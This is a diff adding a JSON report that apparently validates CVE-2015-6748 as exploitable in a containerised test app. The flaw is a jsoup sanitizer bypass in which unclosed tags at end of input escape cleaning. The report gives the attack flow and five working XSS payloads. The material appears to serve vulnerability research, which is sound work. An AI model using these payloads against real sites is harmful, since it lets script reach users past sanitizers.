@@ -1,0 +1,42 @@
+{
+  "blueprint_id": "a83c2173-1971-4d5c-82fa-01479815379f",
+  "cve_id": "CVE-2015-6748",
+  "validation_result": "EXPLOITABLE",
+  "score": 0.95,
+  "tests_passed": 8,
+  "tests_total": 8,
+  "validation_details": {
+    "health_check": true,
+    "closed_tag_detected": true,
+    "unclosed_tag_bypass": true,
+    "parse_drops_tag": true,
+    "clean_fails_to_sanitize": true,
+    "full_bypass_chain": true,
+    "multiple_payloads": true,
+    "closed_vs_unclosed_comparison": true
+  },
+  "vulnerable_functions_coverage": {
+    "TokeniserState$37.read": {
+      "covered": true,
+      "evidence": "EOF handler in BeforeAttributeValue state drops pending tag. 5/5 unclosed tag payloads (img, body, svg, input, div) bypass validation. Properly closed tags ARE detected (control test). Parse shows 0 img tags found for unclosed input vs 1 for closed input."
+    }
+  },
+  "exploitation_evidence": {
+    "bypass_mechanism": "Unclosed HTML tags at EOF are silently dropped by tokenizer (emitTagPending not called). Tags with dangerous event handlers (onerror, onclick, onload, onmouseover) become invisible to jsoup parser and Cleaner.",
+    "attack_flow": "1. Input: '<img src=x onerror=alert(1) x=' (no closing >). 2. jsoup.parse() drops tag entirely. 3. @SafeHtml/Cleaner validation passes (no dangerous elements found). 4. Browser auto-closes tag and executes onerror handler.",
+    "payloads_tested": [
+      "<img src=x onerror=\"alert(1)\" x=",
+      "<body onload=\"alert(1)\" x=",
+      "<svg onload=\"alert(1)\" x=",
+      "<input onfocus=\"alert(1)\" x=",
+      "<div onmouseover=\"alert(1)\" x="
+    ],
+    "all_bypassed_validation": true
+  },
+  "container_info": {
+    "name": "vulnapp-cve-2015-6748",
+    "port": 8317,
+    "image": "vulnapp-cve-2015-6748:latest"
+  },
+  "date_validated": "2026-02-09"
+}
